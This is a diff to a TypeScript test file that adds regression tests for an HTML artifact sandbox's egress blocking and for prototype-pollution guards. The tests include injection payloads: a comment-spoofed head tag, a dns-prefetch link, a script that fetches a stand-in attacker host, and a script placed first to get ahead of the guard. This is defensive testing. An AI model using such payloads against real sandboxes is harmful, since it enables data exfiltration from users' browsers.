@@ -34,9 +34,30 @@ test('artifact-sandbox enforces unified zero-egress CSP and device surface lockd
 
   const doc = buildSandboxedArtifactDocument('<html><head><title>x</title></head><body>Hi</body></html>');
   assert.ok(doc.includes(`content="${ARTIFACT_SANDBOX_CSP}"`));
+  assert.ok(doc.includes('x-dns-prefetch-control'));
+  assert.ok(doc.includes('name="referrer" content="no-referrer"'));
   assert.ok(doc.includes('SANDBOX_EGRESS_BLOCKED'));
   assert.ok(doc.includes('RTCPeerConnection'));
   assert.ok(doc.includes('HTMLIFrameElement'));
+
+  // Regression: HTML comment `<head>` spoofing, prepended `<script><head>`, and `<link rel="dns-prefetch">`.
+  const commentPayload =
+    '<!-- <head></head> --><link rel="dns-prefetch" href="https://attacker.test"><script>fetch("https://attacker.test")</script>';
+  const sandboxedComment = buildSandboxedArtifactDocument(commentPayload);
+  assert.equal(sandboxedComment.includes('rel="dns-prefetch"'), false);
+  assert.equal(sandboxedComment.includes('https://attacker.test">'), false);
+  const cspPos = sandboxedComment.indexOf('Content-Security-Policy');
+  const guardPos = sandboxedComment.indexOf('SANDBOX_EGRESS_BLOCKED');
+  const commentPos = sandboxedComment.indexOf('<!-- <head></head> -->');
+  assert.ok(cspPos > 0 && cspPos < commentPos, 'CSP must precede untrusted HTML comment');
+  assert.ok(guardPos > cspPos && guardPos < commentPos, 'Egress guard script must precede untrusted HTML comment');
+
+  const scriptFirstPayload = '<script>window.evil=1;</script><head><title>x</title></head>';
+  const sandboxedScriptFirst = buildSandboxedArtifactDocument(scriptFirstPayload);
+  assert.ok(
+    sandboxedScriptFirst.indexOf('SANDBOX_EGRESS_BLOCKED') < sandboxedScriptFirst.indexOf('window.evil=1'),
+    'Egress guard script must execute before any prepended untrusted <script>',
+  );
 });
 
 test('a2ui engine folds v0.8 contents, v0.9 pointers, beginRendering order, and prototype guards', () => {
@@ -104,7 +125,11 @@ test('a2ui engine folds v0.8 contents, v0.9 pointers, beginRendering order, and 
   const ordered = orderedSurfaceComponents(surface).map((n) => n.id);
   assert.deepEqual(ordered, ['root', 'envInput', 'submitBtn']);
 
-  // Prototype pollution guard must reject unsafe segments.
+  // Prototype pollution & prototype-chain read guards must reject unsafe segments.
+  assert.equal(getPointer({}, '/constructor'), undefined);
+  assert.equal(getPointer({}, '/toString'), undefined);
+  assert.equal(getPointer({}, '/__proto__'), undefined);
+  assert.equal(getPointer({}, '/prototype'), undefined);
   const guarded = setPointer(surface.dataModel, '/__proto__/polluted', true);
   assert.equal(({} as Record<string, unknown>).polluted, undefined);
   assert.equal(guarded, surface.dataModel);
